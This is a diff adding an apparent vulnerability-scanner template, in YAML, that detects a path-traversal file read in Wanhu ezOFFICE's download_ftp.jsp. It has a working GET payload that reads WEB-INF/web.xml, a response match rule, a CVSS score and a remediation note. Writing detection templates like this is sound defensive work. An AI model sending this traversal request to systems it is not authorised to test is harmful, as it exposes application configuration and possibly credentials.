@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-wanhu-downloadftp-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/defaultroot/download_ftp.jsp?path=/../WEB-INF/&name=aaa&FileName=web.xml'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: path/FileName 参数穿越读取 WEB-INF/web.xml 验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: '<web-app'
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 万户 ezOFFICE
+Lang: [java]
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万户 ezOFFICE download_ftp.jsp 任意文件下载
+    Description: |
+      万户 ezOFFICE OA /defaultroot/download_ftp.jsp 的 path 与 FileName 参数未做路径校验，
+      可穿越读取 WEB-INF 目录下的应用配置等任意文件。
+      判定依据（文件内容回显）：读取 WEB-INF/web.xml，只有响应包含 <web-app 部署描述符特征
+      才判定漏洞，误报率低。
+      已知边界：Java Web 部署均可验证；web.xml 被重命名的环境漏报。
+    Solution: |
+      对 download_ftp.jsp 的 path/FileName 做白名单校验；禁止读取 WEB-INF 等敏感目录。
+  en:
+    Name: Wanhu ezOFFICE download_ftp.jsp Arbitrary File Download
+    Description: |
+      The path and FileName parameters of Wanhu ezOFFICE /defaultroot/download_ftp.jsp lack path
+      validation, allowing traversal reads of WEB-INF deployment descriptors and other files.
+      Detection (file content echo): reads WEB-INF/web.xml and requires the <web-app descriptor
+      signature in the response.
+      Known limits: works on Java web deployments; renamed web.xml causes misses.
+    Solution: |
+      Whitelist path/FileName; forbid reading WEB-INF and other sensitive directories.
